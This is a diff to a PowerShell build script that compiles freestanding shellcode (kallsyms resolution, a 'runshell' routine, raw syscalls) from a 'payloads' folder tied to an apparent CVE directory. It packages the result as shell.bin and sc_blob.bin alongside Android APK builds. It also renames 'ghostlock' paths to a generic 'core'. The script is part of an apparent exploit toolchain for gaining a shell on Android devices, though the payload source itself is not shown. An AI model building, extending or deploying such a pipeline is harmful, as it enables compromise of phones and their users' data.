@@ -69,11 +69,11 @@ Require-File "apksigner.jar" (Join-Path $BT "lib\apksigner.jar") $CONFIG_HINT
 # ---- Project paths ----
 $PROJECT   = $PSScriptRoot
 $SRC_A     = Join-Path $PROJECT "src\android"
-$SRC_BACKEND = Join-Path $PROJECT "src\ghostlock\session\backend"
+$SRC_BACKEND = Join-Path $PROJECT "src\core\session\backend"
 $SRC_DF      = Join-Path $SRC_BACKEND "cve_2026_43284"
 $SRC_S       = Join-Path $SRC_DF "payloads"
 $SRC_O       = Join-Path $PROJECT "src\ondevice"
-$SRC_G     = Join-Path $PROJECT "src\ghostlock"
+$SRC_G     = Join-Path $PROJECT "src\core"
 $BUILD     = Join-Path $PROJECT "build"
 $DIST      = Join-Path $PROJECT "dist\apk"
 $DIST_SC   = Join-Path $PROJECT "dist\shellcode"
@@ -89,18 +89,24 @@ Remove-Item -Recurse -Force "$BUILD\classes", "$BUILD\dex" -ErrorAction Silently
 New-Item -ItemType Directory -Force -Path "$BUILD\classes", "$BUILD\dex" | Out-Null
 
 Write-Output "== [1/9] shellcode"
-& $CC -Oz -ffreestanding -fno-stack-protector -fno-builtin -fno-asynchronous-unwind-tables -fno-unwind-tables -nostdlib -c "$SRC_S\agent_shell.c" -o "$BUILD\agent_shell.o"
-if ($LASTEXITCODE -ne 0) { throw "shellcode compile failed" }
-& $CC -c "$SRC_S\agent_entry.S" -o "$BUILD\agent_entry_shell.o"
+& $CC -Oz -ffreestanding -fno-stack-protector -fno-builtin -fno-asynchronous-unwind-tables -fno-unwind-tables -nostdlib -c "$SRC_S\kallsyms.c" -o "$BUILD\kallsyms.o"
+if ($LASTEXITCODE -ne 0) { throw "shellcode kallsyms compile failed" }
+& $CC -Oz -ffreestanding -fno-stack-protector -fno-builtin -fno-asynchronous-unwind-tables -fno-unwind-tables -nostdlib -c "$SRC_S\main.c" -o "$BUILD\main.o"
+if ($LASTEXITCODE -ne 0) { throw "shellcode main compile failed" }
+& $CC -Oz -ffreestanding -fno-stack-protector -fno-builtin -fno-asynchronous-unwind-tables -fno-unwind-tables -nostdlib -c "$SRC_S\runshell.c" -o "$BUILD\runshell.o"
+if ($LASTEXITCODE -ne 0) { throw "shellcode runshell compile failed" }
+& $CC -c "$SRC_S\entry.S" -o "$BUILD\entry.o"
 if ($LASTEXITCODE -ne 0) { throw "shellcode entry compile failed" }
-& "$LLVM_BIN\ld.lld.exe" -T "$SRC_S\agent.ld" -e agent_entry -o "$BUILD\agent_shell.elf" "$BUILD\agent_entry_shell.o" "$BUILD\agent_shell.o"
+& $CC -c "$SRC_S\syscall.S" -o "$BUILD\syscall.o"
+if ($LASTEXITCODE -ne 0) { throw "shellcode syscall compile failed" }
+& "$LLVM_BIN\ld.lld.exe" -T "$SRC_S\link.ld" -e entry -o "$BUILD\shell.elf" "$BUILD\entry.o" "$BUILD\main.o" "$BUILD\runshell.o" "$BUILD\kallsyms.o" "$BUILD\syscall.o"
 if ($LASTEXITCODE -ne 0) { throw "shellcode link failed" }
-& "$LLVM_BIN\llvm-objcopy.exe" -O binary "$BUILD\agent_shell.elf" "$BUILD\agent_shell.bin"
+& "$LLVM_BIN\llvm-objcopy.exe" -O binary "$BUILD\shell.elf" "$BUILD\shell.bin"
 if ($LASTEXITCODE -ne 0) { throw "shellcode objcopy failed" }
-Copy-Item "$BUILD\agent_shell.bin" "$DIST_SC\agent_shell.bin" -Force
-Copy-Item "$BUILD\agent_shell.bin" "$DIST_SC\sc_blob.bin" -Force
-Copy-Item "$BUILD\agent_shell.bin" "$BUILD\sc_blob.bin" -Force
-Get-Item "$DIST_SC\agent_shell.bin" | Select-Object Name, Length
+Copy-Item "$BUILD\shell.bin" "$DIST_SC\shell.bin" -Force
+Copy-Item "$BUILD\shell.bin" "$DIST_SC\sc_blob.bin" -Force
+Copy-Item "$BUILD\shell.bin" "$BUILD\sc_blob.bin" -Force
+Get-Item "$DIST_SC\shell.bin" | Select-Object Name, Length
 
 Write-Output "== [2/9] profile_template"
 & node "$PROJECT\scripts\gen_profile_v2.js" "$PROJECT\config\cfg_imgalias.json" "$DIST_PR\profile_template.bin"
